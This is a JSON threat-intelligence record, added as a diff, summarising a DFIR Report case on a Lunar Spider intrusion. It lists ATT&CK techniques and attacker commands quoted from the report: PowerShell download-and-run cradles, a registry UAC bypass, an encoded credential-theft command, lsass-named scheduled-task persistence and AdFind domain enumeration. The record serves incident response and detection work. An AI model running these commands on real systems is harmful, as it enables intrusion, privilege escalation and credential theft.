@@ -1,0 +1,400 @@
+{
+ "id": "2025-09-29-dfir-report-from-a-single-click-how-lunar-spider-enabled-a-near-two-month",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "From a Single Click: How Lunar Spider Enabled a Near Two-Month Intrusion",
+ "url": "https://thedfirreport.com/2025/09/29/from-a-single-click-how-lunar-spider-enabled-a-near-two-month-intrusion/",
+ "published": "2025-09-29",
+ "summary": "Key Takeaways The intrusion began with a Lunar Spider linked JavaScript file disguised as a tax form that downloaded and executed Brute Ratel via a MSI installer. Multiple types of malware were deployed across the intrusion, including Latrodectus, Brute Ratel C4, Cobalt Strike, BackConnect, and a custom .NET backdoor. Credentials were harvested from several sources […]",
+ "techniques": [
+  "T1134",
+  "T1560.001",
+  "T1548.002",
+  "T1555.003",
+  "T1552.001",
+  "T1078.002",
+  "T1087.002",
+  "T1069.002",
+  "T1482",
+  "T1189",
+  "T1027.013",
+  "T1048",
+  "T1048.003",
+  "T1210",
+  "T1083",
+  "T1070.004",
+  "T1105",
+  "T1059.007",
+  "T1027.016",
+  "T1570",
+  "T1087.001",
+  "T1069.001",
+  "T1003.001",
+  "T1204.002",
+  "T1036",
+  "T1046",
+  "T1135",
+  "T1571",
+  "T1059.001",
+  "T1055",
+  "T1547.001",
+  "T1021.001",
+  "T1018",
+  "T1218.011",
+  "T1053.005",
+  "T1518.001",
+  "T1569.002",
+  "T1021.002",
+  "T1082",
+  "T1033",
+  "T1071.001",
+  "T1059.003",
+  "T1222.001",
+  "T1047"
+ ],
+ "cves": [
+  "CVE-2020-1472"
+ ],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /K chcp 65001 && c: && cd c:\\",
+   "program": "cmd.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"cmd.exe\" /c schtasks /create /tn \"SchedulerLsass\" /tr \"%ALLUSERSPROFILE%\\USOShared\\lsassa.exe\" /sc onstart",
+   "program": "cmd.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "rundll32 cron801.dl_,lvQkzdrFdILT",
+   "program": "rundll32.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "rundll32 %ALLUSERSPROFILE%\\sys.dll,StartUp471",
+   "program": "rundll32.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKCU\\Software\\Classes\\ms-settings\\shell\\open\\command\" /f /d \"cmd.exe /c powershell -nop -w hidden -c \"IEX (New-Object Net.Webclient).DownloadString('http://127.0.0.1:11664/')\"",
+   "program": "reg.exe",
+   "truncated": true,
+   "section": "Privilege Escalation"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKCU\\Software\\Classes\\ms-settings\\shell\\open\\command\" /v DelegateExecute /f /d \"cmd.exe /c powershell -nop -w hidden -c \"IEX (New-Object Net.Webclient).DownloadString('http://127.0.0.1:11664/')\"",
+   "program": "reg.exe",
+   "truncated": true,
+   "section": "Privilege Escalation"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"cmd.exe\" /c powershell -nop -w hidden -c \"IEX (New-Object Net.Webclient).DownloadString('http://127.0.0.1:11664/')\"",
+   "program": "cmd.exe",
+   "section": "Privilege Escalation"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\Windows\\syswow64\\windowspowershell\\v1.0\\powershell.exe\" -Version 5.1 -s -NoLogo -NoProfile",
+   "program": "powershell.exe",
+   "section": "Privilege Escalation"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKCU\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Windows",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -nop -exec bypass -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAGMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQAyADcALgAwAC4AMAAuADEAOgAyADQAMAAwADMALwAnACkAOwAgAFYAZQBlAGEAbQAtAEcAZQB0AC0AQwByAGUAZABzAC4AcABzADEA",
+   "program": "powershell.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nltest /domain_trusts /all_trusts",
+   "program": "nltest.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net view /all /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \"Domain Admins\" /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net config workstation",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "wmic.exe /node:localhost /namespace:\\\\root\\SecurityCenter2 path AntiVirusProduct Get DisplayName | findstr /V /B /C:displayName || echo No Antivirus installed",
+   "program": "wmic.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "whoami /groups",
+   "program": "whoami.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nltest /dclist:domain.local",
+   "program": "nltest.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net view REDACTED",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net user REDACTED /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nltest /dsgetdc:domain.local",
+   "program": "nltest.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -f \"(objectcategory=person)\" >> ad_users.txt",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -f \"objectcategory=computer\" >> ad_computers.txt%W",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -f \"(objectcategory=organizationalUnit)\" > ad_ous.txt",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -subnets -f (objectCategory=subnet)> ad_subnets.txt",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -gcb -sc trustdmp > ad_trustdmp.txt",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "adfind.exe -f \"&(objectCategory=computer)(operatingSystem=*server*)\" -csv > ad_servers.csv",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "wmic /node:REDACTED logicaldisk list brief %WINDIR%\\system32\\cmd.exe /C ping -n 1 REDACTED",
+   "program": "wmic.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "attrib %USERPROFILE%\\Pictures\\ad_users.txt",
+   "program": "attrib.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "attrib -a -s -h -r /s %USERPROFILE%\\Pictures\\ad_users.txt",
+   "program": "attrib.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "attrib %USERPROFILE%\\Pictures\\*.*",
+   "program": "attrib.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "attrib -a +s +h -r /s %USERPROFILE%\\Pictures\\ad_users.txt",
+   "program": "attrib.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c start \"\" C:\\Windows\\explorer.exe shell:mycomputerfolder",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\Windows\\system32\\NOTEPAD.EXE\" \"C:\\Users\\<username>\\Pictures\\ad_users.txt\"",
+   "program": "notepad.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "icacls C:\\Users\\<username>\\Pictures\\ad_users.txt /setowner \"<local user>\" /T /C",
+   "program": "icacls.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "icacls C:\\Users\\<username>\\Pictures\\ad_users.txt /setowner \"<domain>\\<local user>\" /T /C",
+   "program": "icacls.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "icacls \"C:\\Users\\<username>\\Pictures\\ad_users.txt\" /reset /T",
+   "program": "icacls.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "quser <REDACTED HOSTNAME>",
+   "program": "quser.exe",
+   "truncated": true,
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "IEX (New-Object Net.Webclient).DownloadString('http://127.0.0.1:49157/'); Invoke-ShareFinder -CheckShareAccess -Verbose | Tee-Object ShareFinder.txt",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "AdFind.exe -b dc=domain,dc=local -f (objectcategory=person) > adflogs\\domain.local_ad_users.txt",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "AdFind.exe -b dc=domain,dc=local -f (objectcategory=computer) > adflogs\\domain.local_ad_computers.txt",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "AdFind.exe -b dc=domain,dc=local -f (objectcategory=organizationalUnit) >",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "AdFind.exe dc=domain,dc=local -subnets -f (objectcategory=subnet) > adflogs\\domain.local_ad_subnets.txt",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "AdFind.exe -b dc=domain,dc=local -f (objectcategory=group) > adflogs\\domain.local_ad_group.txt",
+   "program": "adfind.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"7z.exe\" a -mx1 -r0 adflogs.zip adflogs",
+   "program": "7z.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\programdata\\sihosts.exe",
+   "section": "Exfiltration"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\cmd.exe",
+   "section": "Indicators"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\wbem\\wmic.exe",
+   "section": "Indicators"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\WINDOWS\\SYSTEM32\\rundll32.exe",
+   "section": "Indicators"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "%windir%\\syswow64\\gpupdate.exe",
+   "section": "Indicators"
+  }
+ ]
+}
